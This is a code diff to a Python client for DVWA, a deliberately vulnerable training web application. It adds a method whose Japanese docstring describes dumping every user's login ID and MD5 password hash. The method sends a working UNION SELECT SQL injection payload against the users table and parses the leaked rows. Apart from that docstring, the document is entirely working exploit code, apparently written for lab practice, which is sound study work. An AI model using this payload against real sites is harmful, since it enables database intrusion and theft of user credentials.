@@ -11,6 +11,7 @@ import urllib.parse
 import urllib.request
 
 TOKEN_RE = re.compile(r"name='user_token' value='([0-9a-f]+)'")
+SQLI_ROW_RE = re.compile(r"First name: (.*?)<br />Surname: (.*?)</pre>")
 
 
 class DvwaClient:
@@ -72,3 +73,15 @@ class DvwaClient:
         """
         body = self._get("/vulnerabilities/authbypass/get_user_data.php")
         return json.loads(body)
+
+    def dump_users_via_sqli(self):
+        """
+        SQL Injection (vulnerabilities/sqli) の UNION SELECT で、
+        本来は first_name/last_name しか返ってこないはずのクエリに
+        user/password列を割り込ませ、全ユーザーのログインIDと
+        パスワードのMD5ハッシュを直接ダンプする。
+        """
+        payload = "%' UNION SELECT user, password FROM users#"
+        query = urllib.parse.urlencode({"id": payload, "Submit": "Submit"})
+        body = self._get(f"/vulnerabilities/sqli/?{query}")
+        return SQLI_ROW_RE.findall(body)
